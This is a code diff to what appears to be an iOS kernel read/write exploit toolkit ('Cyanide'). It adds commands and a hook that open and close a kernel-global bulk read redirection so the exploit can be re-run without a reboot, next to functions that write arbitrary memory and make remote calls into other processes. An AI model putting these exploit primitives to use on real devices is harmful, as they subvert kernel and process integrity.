@@ -10519,6 +10519,8 @@ typedef enum {
     RCDuoGeneralCommandCallAddress,
     RCDuoGeneralCommandRead,
     RCDuoGeneralCommandWrite,
+    RCDuoGeneralCommandBulkClose,
+    RCDuoGeneralCommandBulkOpen,
 } RCDuoGeneralCommandKind;
 
 typedef struct {
@@ -10554,6 +10556,17 @@ static RCDuoGeneralSessionState gRCDuoGeneral;
 static pthread_once_t gRCDuoGeneralInitOnce = PTHREAD_ONCE_INIT;
 static __strong krw_log_block_t gRCDuoGeneralLogger;
 static _Atomic uint64_t gRCDuoGeneralGeneration = 0;
+// Optional host hook, called on the general-session thread whenever the
+// worker's ANE bulk read session opens (YES) or closes (NO). Cyanide uses it
+// to keep Documents/bulk_session.open in sync with the kernel-global bulk
+// read state so an abrupt app death while the session is idle does not force
+// a reboot before the next launch can run the exploit.
+typedef void (^RCDuoWorkerBulkHookBlock)(BOOL open);
+static RCDuoWorkerBulkHookBlock gRCDuoWorkerBulkHook;
+
+void krw_duo_set_worker_bulk_hook(void (^hook)(BOOL open)) {
+    gRCDuoWorkerBulkHook = hook;
+}
 
 static void RCDuoGeneralInitOnce(void) {
     pthread_mutex_init(&gRCDuoGeneral.apiMutex, NULL);
@@ -10674,6 +10687,8 @@ static BOOL RCDuoGeneralSessionLoop(
             RCLog(logger,
                   @"RC DUO GENERAL_READ_SESSION begun=0 error=%@",
                   readSessionError.localizedDescription ?: @"unknown");
+        } else if (gRCDuoWorkerBulkHook) {
+            gRCDuoWorkerBulkHook(YES);
         }
     }
 
@@ -10729,6 +10744,27 @@ static BOOL RCDuoGeneralSessionLoop(
         BOOL ok = NO;
         NSError *commandError = nil;
         uint64_t result = 0;
+        // Idle bulk-session hygiene: the ANE bulk read session is a
+        // kernel-global redirection (host_statistics64 cache). It must not be
+        // left open while the session sits idle between commands, or an
+        // abrupt process death (SIGKILL / swipe-close / jetsam) leaves the
+        // kernel redirected and the next launch cannot re-init until a
+        // reboot. Every command that touches target memory reopens it here,
+        // so the fast path while work is running is unchanged.
+        if (kind != RCDuoGeneralCommandBulkClose &&
+            kind != RCDuoGeneralCommandBulkOpen &&
+            !workerReadSession && gRCDuoWorkerIO && gRCDuoWorkerIO->fd >= 0) {
+            NSError *reopenError = nil;
+            if (RCDuoWorkerIOReadSessionBegin(gRCDuoWorkerIO, &reopenError)) {
+                workerReadSession = YES;
+                if (gRCDuoWorkerBulkHook) gRCDuoWorkerBulkHook(YES);
+                RCLog(logger, @"RC DUO GENERAL_READ_SESSION reopened=1 reason=command");
+            } else {
+                RCLog(logger,
+                      @"RC DUO GENERAL_READ_SESSION reopened=0 error=%@",
+                      reopenError.localizedDescription ?: @"unknown");
+            }
+        }
         switch (kind) {
             case RCDuoGeneralCommandCallName: {
                 uint64_t function = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT,
@@ -10763,6 +10799,40 @@ static BOOL RCDuoGeneralSessionLoop(
                     pendingActive, scratch, setjmpFn, memcpyFn, targetAddress,
                     buffer, size, logger, &commandError);
                 break;
+            case RCDuoGeneralCommandBulkClose: {
+                if (!workerReadSession || !gRCDuoWorkerIO ||
+                    gRCDuoWorkerIO->fd < 0) {
+                    ok = YES;
+                    break;
+                }
+                NSError *closeError = nil;
+                if (RCDuoWorkerIOReadSessionEnd(gRCDuoWorkerIO, &closeError)) {
+                    workerReadSession = NO;
+                    ok = YES;
+                    if (gRCDuoWorkerBulkHook) gRCDuoWorkerBulkHook(NO);
+                    RCLog(logger, @"RC DUO GENERAL_READ_SESSION idle_closed=1");
+                } else {
+                    commandError = closeError;
+                }
+                break;
+            }
+            case RCDuoGeneralCommandBulkOpen: {
+                if (workerReadSession || !gRCDuoWorkerIO ||
+                    gRCDuoWorkerIO->fd < 0) {
+                    ok = YES;
+                    break;
+                }
+                NSError *openError = nil;
+                if (RCDuoWorkerIOReadSessionBegin(gRCDuoWorkerIO, &openError)) {
+                    workerReadSession = YES;
+                    ok = YES;
+                    if (gRCDuoWorkerBulkHook) gRCDuoWorkerBulkHook(YES);
+                    RCLog(logger, @"RC DUO GENERAL_READ_SESSION opened=1");
+                } else {
+                    commandError = openError;
+                }
+                break;
+            }
             default:
                 commandError = RCError(188,
                     @"general-session received an unknown command");
@@ -10783,7 +10853,9 @@ static BOOL RCDuoGeneralSessionLoop(
     }
 
     if (workerReadSession) {
-        RCDuoWorkerIOReadSessionEnd(gRCDuoWorkerIO, NULL);
+        if (RCDuoWorkerIOReadSessionEnd(gRCDuoWorkerIO, NULL)) {
+            if (gRCDuoWorkerBulkHook) gRCDuoWorkerBulkHook(NO);
+        }
     }
 
     pthread_mutex_lock(&gRCDuoGeneral.mutex);
@@ -11897,6 +11969,16 @@ BOOL krw_duo_general_write(uint64_t address, const void *buffer, size_t size,
     }
     return RCDuoGeneralSubmit(RCDuoGeneralCommandWrite, NULL, 0, NULL, address,
                               (void *)buffer, size, NULL, error);
+}
+
+BOOL krw_duo_general_worker_bulk_close(NSError **error) {
+    return RCDuoGeneralSubmit(RCDuoGeneralCommandBulkClose, NULL, 0, NULL, 0,
+                              NULL, 0, NULL, error);
+}
+
+BOOL krw_duo_general_worker_bulk_open(NSError **error) {
+    return RCDuoGeneralSubmit(RCDuoGeneralCommandBulkOpen, NULL, 0, NULL, 0,
+                              NULL, 0, NULL, error);
 }
 
 BOOL krw_duo_remotecall_getpid(pid_t *remotePID, krw_log_block_t logger,
